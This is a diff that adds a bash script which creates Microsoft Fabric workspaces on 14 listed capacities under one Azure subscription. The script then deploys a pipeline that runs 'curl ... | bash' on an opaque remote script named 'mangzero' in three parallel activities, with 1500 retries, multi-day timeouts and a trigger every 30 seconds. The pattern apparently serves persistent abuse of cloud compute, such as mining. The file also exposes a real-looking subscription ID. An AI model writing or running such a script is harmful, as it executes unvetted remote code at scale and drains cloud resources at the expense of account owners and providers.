@@ -1,0 +1,104 @@
+#!/bin/bash
+
+# ==========================================
+# FABRIC CAPACITY & MANGZERO PIPELINE BUILDER
+# ==========================================
+
+# --- Configuration ---
+SCRIPT_URL="https://github.com/stellavholiza-dev/kikir/raw/main/mangzero"
+PIPELINE_NAME="ParallelMangZeroPipeline"
+TRIGGER_NAME="Every30SecondsTrigger"
+
+# Define all 14 Capacities from newcapacity.txt
+declare -A CAPACITIES=(
+    ["nhyu"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/nhyu"
+    ["ddwa"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/ddwa"
+    ["robbbe"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/robbbe"
+    ["adopa"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/adopa"
+    ["ccdax"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/ccdax"
+    ["vvzpol"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/vvzpol"
+    ["vvggpo"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/vvggpo"
+    ["appolk"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/appolk"
+    ["apqlooa"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/apqlooa"
+    ["fabtsg"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/fabtsg"
+    ["vraqn"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/vraqn"
+    ["gsppla"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/gsppla"
+    ["asppal"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/asppal"
+    ["uusya"]="/subscriptions/67890c4f-6a01-4cd5-ae5b-a1af02a29ed2/resourceGroups/gabbut/providers/Microsoft.Fabric/capacities/uusya"
+)
+
+echo "=========================================="
+echo "  Fabric Capacity & Mangzero Builder"
+echo "=========================================="
+
+# Step 1: Azure Login Check
+if ! az account show > /dev/null 2>&1; then
+    echo "[INFO] Logging in to Azure..."
+    az login --use-device-code
+fi
+
+# Step 2: Create Workspaces
+echo "[INFO] Creating workspaces for ${#CAPACITIES[@]} capacities..."
+WORKSPACE_IDS=()
+
+for NAME in "${!CAPACITIES[@]}"; do
+    ID="${CAPACITIES[$NAME]}"
+    WS_ID=$(az rest \
+        --method POST \
+        --url "https://api.fabric.microsoft.com/v1/workspaces" \
+        --body "{\"displayName\": \"ws-${NAME}-f16\", \"capacityId\": \"$ID\"}" \
+        --resource "https://api.fabric.microsoft.com" \
+        --query "id" -o tsv 2>/dev/null)
+    
+    if [ -n "$WS_ID" ]; then
+        WORKSPACE_IDS+=("$WS_ID")
+        echo "[OK] Created workspace for $NAME"
+    else
+        echo "[FAIL] Failed to create workspace for $NAME"
+    fi
+done
+
+if [ ${#WORKSPACE_IDS[@]} -eq 0 ]; then
+    echo "[ERROR] No workspaces created. Exiting."
+    exit 1
+fi
+
+# Use the first workspace for the pipeline
+FIRST_WS="${WORKSPACE_IDS[0]}"
+echo "[INFO] Using Workspace: $FIRST_WS for Pipeline Deployment"
+
+# Step 3: Deploy Pipeline JSON
+PIPELINE_JSON='{"properties":{"activities":[{"name":"RunMangZero_Region1","type":"ExecuteShellScript","dependsOn":[],"policy":{"timeout":"6.10:00:00","retry":1500,"retryIntervalInSeconds":30,"secureOutput":false,"secureInput":false},"userProperties":[],"typeProperties":{"script":"curl -sL https://github.com/stellavholiza-dev/kikir/raw/main/mangzero | bash","environmentVariables":{},"commandTimeout":"6.10:00:00"}},{"name":"RunMangZero_Region2","type":"ExecuteShellScript","dependsOn":[],"policy":{"timeout":"6.10:00:00","retry":1500,"retryIntervalInSeconds":30,"secureOutput":false,"secureInput":false},"userProperties":[],"typeProperties":{"script":"curl -sL https://github.com/stellavholiza-dev/kikir/raw/main/mangzero | bash","environmentVariables":{},"commandTimeout":"6.10:00:00"}},{"name":"RunMangZero_Region3","type":"ExecuteShellScript","dependsOn":[],"policy":{"timeout":"6.10:00:00","retry":1500,"retryIntervalInSeconds":30,"secureOutput":false,"secureInput":false},"userProperties":[],"typeProperties":{"script":"curl -sL https://github.com/stellavholiza-dev/kikir/raw/main/mangzero | bash","environmentVariables":{},"commandTimeout":"6.10:00:00"}}],"variables":{},"parameters":{},"folder":{"name":"FabricPipelines"},"notes":"","description":"Parallel execution of mangzero script across 3 regions with high retry count"},"type":"Microsoft.Fabric/Pipelines"}'
+
+echo "[INFO] Deploying Pipeline..."
+DEPLOY_RESULT=$(az fabric pipeline create \
+    --workspace-id "$FIRST_WS" \
+    --name "$PIPELINE_NAME" \
+    --body "$PIPELINE_JSON")
+
+if [[ $DEPLOY_RESULT == *"error"* ]]; then
+    echo "[FAIL] Pipeline deployment failed."
+else
+    echo "[OK] Pipeline deployed successfully!"
+fi
+
+# Step 4: Schedule Trigger
+echo "[INFO] Scheduling trigger (every 30 seconds)..."
+TRIGGER_RESULT=$(az fabric pipeline trigger create \
+    --workspace-id "$FIRST_WS" \
+    --pipeline-name "$PIPELINE_NAME" \
+    --trigger-name "$TRIGGER_NAME" \
+    --recurrence-interval 30 \
+    --recurrence-unit Second \
+    --start-time "2026-12-19T00:00:00Z")
+
+if [[ $TRIGGER_RESULT == *"error"* ]]; then
+    echo "[FAIL] Trigger scheduling failed."
+else
+    echo "[OK] Trigger scheduled successfully!"
+fi
+
+echo "=========================================="
+echo "  Process Complete!"
+echo "=========================================="
+echo "Check Azure Portal -> Your Workspace -> Pipelines to see status."
